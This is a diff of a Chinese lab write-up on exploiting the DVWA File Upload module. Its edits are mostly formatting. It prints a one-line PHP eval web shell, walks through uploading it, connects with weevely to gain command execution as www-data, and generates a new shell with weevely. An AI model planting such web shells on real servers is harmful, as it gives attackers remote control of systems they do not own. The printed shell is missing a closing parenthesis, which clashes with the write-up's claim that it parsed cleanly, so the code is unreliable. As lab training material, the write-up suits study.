@@ -11,36 +11,36 @@
 ## 复现过程
 
 ### 1.构造木马文件
-本地新建'shell.php'文件，内容如下(由deepseek生成，仅限用于本地授权靶场测试)：
+本地新建`shell.php`文件，内容如下(由deepseek生成，仅限用于本地授权靶场测试)：
 
      <?php @eval($_POST['cmd'];?>
 
-原理：'eval'会把POST参数'cmd'传来的字符当作.php代码运行，因此只需要通过HTTP请求发送命令即可原创操控
+原理：`eval`会把POST参数`cmd`传来的字符当作.php代码运行，因此只需要通过HTTP请求发送命令即可原创操控
 
 ### 2.上传
 进入DVWA左侧菜单的File Upload模块，选择刚才新建的文件上传，页面提示上传成功，并返回路径：
-'../../hackable/uploads/shell.php'
+`../../hackable/uploads/shell.php`
 
 ### 3.验证文件落地
-浏览器访问'http://(ip)/hackable/uploads/shell.php'，页面显示空白且无报错，说明文件已存在于服务器且被PHP解析
+浏览器访问`http://(ip)/hackable/uploads/shell.php`，页面显示空白且无报错，说明文件已存在于服务器且被PHP解析
 
 ### 4.连接WebShell
 使用Kali自带的weevely连接：
 
     weevely http://(ip)/hackable/uploads/shell.php cmd
 
-进入'weevely>'交互界面后执行'whoami'，返回'www-data'，确认已获得服务器命令执行权限
+进入`weevely>`交互界面后执行`whoami`，返回`www-data`，确认已获得服务器命令执行权限
 
 ### 5.踩坑记录
-第一次使用手写的'shell.php'连接weevely时报错'Backdoor communication failed'，排查后发现是手写木马与靶机PHP7.0环境不兼容。改用weevely自带生成器重新生成木马：
-
+第一次使用手写的`shell.php`连接weevely时报错`Backdoor communication failed`，排查后发现是手写木马与靶机PHP7.0环境不兼容。改用weevely自带生成器重新生成木马：
+```
    weevely generate cmd new_shell.php
-
+```
 ### 6.配置审计(延伸)
-连接成功后执行':audit_phpconf'，发现靶机PHP配置存在多项高危项：
--'open_bassedir'未限制，可访问任意目录
--'exec'、'system'、'shell_exec'等危险函数全部可用
--'phpinfo'等信息泄露函数开放
+连接成功后执行`:audit_phpconf`，发现靶机PHP配置存在多项高危项：
+-`open_bassedir`未限制，可访问任意目录
+-`exec`、`system`、`shell_exec`等危险函数全部可用
+-`phpinfo`等信息泄露函数开放
 
 这意味着即使后续禁用了部分函数，仍有较大绕过空间
 
